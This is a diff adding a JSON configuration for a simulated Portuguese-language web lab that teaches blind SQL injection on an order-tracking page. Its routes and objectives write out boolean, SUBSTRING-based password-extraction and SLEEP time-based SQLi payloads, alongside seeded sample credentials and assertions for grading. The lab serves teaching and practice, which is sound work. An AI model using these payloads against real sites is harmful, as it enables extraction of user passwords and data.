@@ -1,0 +1,121 @@
+{
+  "schema_version": 1,
+  "site": {
+    "hostname": "rastreio.weblab.test",
+    "title": "Rastreio WebLab",
+    "entry_path": "/rastreio",
+    "services": [
+      { "port": 80, "proto": "tcp", "service": "http", "state": "open", "banner": "nginx - Rastreio WebLab" },
+      { "port": 443, "proto": "tcp", "service": "https", "state": "open", "banner": "TLS 1.2 - Rastreio WebLab" },
+      { "port": 3306, "proto": "tcp", "service": "mysql", "state": "filtered", "banner": "MySQL (interno)" }
+    ],
+    "initial_state": {
+      "tables": {
+        "pedidos": [
+          { "id": "1001", "cliente": "Marina Alves", "status": "Em transporte", "previsao": "27/12" },
+          { "id": "1002", "cliente": "Rafael Pinto", "status": "Entregue", "previsao": "24/12" }
+        ],
+        "usuarios": [
+          { "id": "u1", "usuario": "admin", "senha": "C0fr3-Bl1nd!2024", "papel": "Administrador" },
+          { "id": "u2", "usuario": "suporte", "senha": "suporte123", "papel": "Operador" }
+        ]
+      },
+      "sessions": {}
+    }
+  },
+  "routes": [
+    {
+      "method": "GET",
+      "path": "/rastreio",
+      "handler": [
+        { "op": "respond", "status": 200, "template": "rastreio" }
+      ]
+    },
+    {
+      "method": "GET",
+      "path": "/consulta",
+      "match": { "query": { "pedido": "1' AND '1'='1" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "boolean_verdadeiro" }
+      ]
+    },
+    {
+      "method": "GET",
+      "path": "/consulta",
+      "match": { "query": { "pedido": "1' AND '1'='2" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "boolean_falso" }
+      ]
+    },
+    {
+      "method": "GET",
+      "path": "/consulta",
+      "match": { "query": { "pedido": "' AND SUBSTRING((SELECT senha FROM usuarios LIMIT 1),1,1)='C'-- -" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "extracao_caractere" }
+      ]
+    },
+    {
+      "method": "GET",
+      "path": "/consulta",
+      "match": { "query": { "pedido": "' OR SLEEP(5)-- -" } },
+      "handler": [
+        { "op": "respond", "status": 200, "template": "atraso_temporal" }
+      ]
+    },
+    {
+      "method": "GET",
+      "path": "/consulta",
+      "handler": [
+        {
+          "op": "db_find",
+          "table": "pedidos",
+          "where": { "id": "{{query.pedido}}" },
+          "as": "pedido",
+          "single": true,
+          "on_empty": { "status": 200, "template": "resultado_negativo" }
+        },
+        { "op": "respond", "status": 200, "template": "resultado_positivo" }
+      ]
+    }
+  ],
+  "templates": {
+    "rastreio": "<main><h1>Rastreio WebLab</h1><p>Consulte a situacao de um pedido pelo numero. A pagina so informa se o pedido existe, ela nao mostra os dados de outros clientes.</p><form method=\"GET\" action=\"/consulta\"><label>Numero do pedido <input name=\"pedido\" value=\"1001\"></label><button type=\"submit\">Consultar</button></form></main>",
+    "resultado_positivo": "<main><h1>Rastreio WebLab</h1><p class=\"ok\">Pedido encontrado. A situacao atual e: {{pedido.status}}.</p><form method=\"GET\" action=\"/consulta\"><label>Numero do pedido <input name=\"pedido\"></label><button type=\"submit\">Consultar</button></form><p><a href=\"/rastreio\">Nova consulta</a></p></main>",
+    "resultado_negativo": "<main><h1>Rastreio WebLab</h1><p class=\"erro\">Nenhum pedido encontrado com esse numero.</p><form method=\"GET\" action=\"/consulta\"><label>Numero do pedido <input name=\"pedido\"></label><button type=\"submit\">Consultar</button></form><p><a href=\"/rastreio\">Nova consulta</a></p></main>",
+    "boolean_verdadeiro": "<main><h1>Rastreio WebLab</h1><p class=\"ok\">Pedido encontrado. A situacao atual e: Em transporte.</p><p class=\"lab-nota\">diferenca-booleana-confirmada: a condicao injetada ' AND '1'='1 foi avaliada como verdadeira, entao a consulta devolveu a linha e a pagina voltou ao estado positivo. Num alvo real o sinal e justamente este, a resposta ser igual a de um pedido existente.</p></main>",
+    "boolean_falso": "<main><h1>Rastreio WebLab</h1><p class=\"erro\">Nenhum pedido encontrado com esse numero.</p><p class=\"lab-nota\">condicao-booleana-falsa: a condicao injetada ' AND '1'='2 foi avaliada como falsa, entao a consulta nao devolveu linha e a pagina caiu no estado negativo. Comparar este estado com o verdadeiro e o que vaza o bit de informacao.</p></main>",
+    "extracao_caractere": "<main><h1>Rastreio WebLab</h1><p class=\"ok\">Pedido encontrado. A situacao atual e: Em transporte.</p><p class=\"lab-nota\">caractere-confirmado: C -- a condicao SUBSTRING da senha do admin na posicao 1 igual a C foi avaliada como verdadeira, confirmando o primeiro caractere sem que a pagina mostre a senha. Repetindo por posicao e por letra o atacante reconstroi o segredo caractere a caractere.</p></main>",
+    "atraso_temporal": "<main><h1>Rastreio WebLab</h1><p class=\"ok\">Pedido encontrado. A situacao atual e: Em transporte.</p><p class=\"lab-nota\">resposta-atrasada-5000-ms: o SLEEP(5) foi executado antes da resposta. Num alvo real nao existiria este texto, o sinal seria somente o tempo de resposta maior, aqui o lab assume o atraso no corpo para ensinar o conceito sem dormir de verdade.</p></main>"
+  },
+  "objectives": [
+    {
+      "id": "sqli-blind-boolean",
+      "kind": "request",
+      "title": "Infira informacao por SQLi cego booleano",
+      "description": "A consulta de pedido nao ecoa dados, mas a pagina muda conforme a condicao SQL seja verdadeira ou falsa. Envie no campo pedido o payload 1' AND '1'='1 e observe o estado positivo (pedido encontrado), depois envie 1' AND '1'='2 e observe o estado negativo. Essa diferenca confirma a injecao e vaza um bit de informacao por vez.",
+      "assert": { "method": "GET", "status": 200, "body_includes": "diferenca-booleana-confirmada" },
+      "vuln_state": "open"
+    },
+    {
+      "id": "sqli-blind-extract",
+      "kind": "request",
+      "title": "Extraia o segredo caractere a caractere",
+      "description": "Com a condicao booleana funcionando, use SUBSTRING para testar uma letra do segredo por vez. No campo pedido envie ' AND SUBSTRING((SELECT senha FROM usuarios LIMIT 1),1,1)='C'-- - e a pagina volta ao estado positivo, confirmando que o primeiro caractere da senha do admin e C. Variando a posicao e a letra voce reconstroi a senha inteira sem que ela apareca na tela.",
+      "assert": { "method": "GET", "status": 200, "body_includes": "caractere-confirmado: C" },
+      "vuln_state": "open"
+    },
+    {
+      "id": "sqli-blind-time",
+      "kind": "request",
+      "title": "Confirme a injecao por tempo (time-based)",
+      "description": "Quando nem o estado da pagina muda, resta o tempo. No campo pedido envie ' OR SLEEP(5)-- - para forcar o banco a aguardar antes de responder. Num alvo real voce mediria a demora da resposta, aqui o lab sinaliza o atraso no proprio corpo para ensinar a tecnica sem dormir de verdade.",
+      "assert": { "method": "GET", "status": 200, "body_includes": "resposta-atrasada-5000-ms" },
+      "vuln_state": "open"
+    }
+  ],
+  "i18n": {
+    "runner.title": "Rastreio WebLab",
+    "runner.address_label": "Endereco"
+  }
+}
